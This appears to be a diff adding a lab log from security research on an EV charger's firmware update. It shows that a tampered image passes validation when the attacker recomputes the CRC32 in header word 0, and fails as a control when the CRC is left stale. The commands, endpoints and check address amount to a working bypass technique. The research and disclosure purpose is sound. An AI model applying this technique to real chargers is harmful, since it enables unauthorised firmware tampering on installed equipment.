@@ -1,0 +1,18 @@
+# Same tampering, header word 0 left at the vendor CRC (negative control)
+$ FIXCRC=0 FINISH=0 python _work/emu_run.py poc7 poc_full        (fresh boot, same vendor image, same lab model)
+
+tampered byte : file offset 0x5e441  ("N" of <title>MENNEKES AMTRON</title> at 0x5e439 -> <title>MENXEKES AMTRON</title>)
+vendor image  : SHA-256 ba288eea64ee82f1abde82e30a320c437cef2bf7726eb9ce6783b9b1887e7f2c   word0 (CRC32) c83bb237
+
+poc6  CRC re-computed by the attacker  SHA-256 acee4621a5b351da4a4448dbf9d94cdd4e7099d37cb4da2cff59bedd59fb7e6a
+        header word0 = d418d0cc ; crc32(file[4:4+E-S]) of this image = d418d0cc
+        3081/3081 SendSWBlock -> 200 OK
+        GET  /MHCP/1.0/ValidateSWUpdate           HTTP/1.1 200 OK  {"SWStatus":"OK"}
+        GET  /MHCP/1.0/FinishSWUpdate             HTTP/1.1 200 OK  {"SWStatus":"OK"}
+
+poc7  CRC left stale (control)        SHA-256 bfce9f9b52a744ea25c8155aaea0f072df60ef6c05e1610b2ba10854a858d02c
+        header word0 = c83bb237 ; crc32(file[4:4+E-S]) of this image = d418d0cc
+        3081/3081 SendSWBlock -> 200 OK
+        GET  /MHCP/1.0/ValidateSWUpdate           HTTP/1.1 200 OK  {"SWStatus":"Not validated"}
+
+# Server side, this difference is the whole decision (0x08021B4E): ~crc32(staged[4..E]) must equal staged word 0.
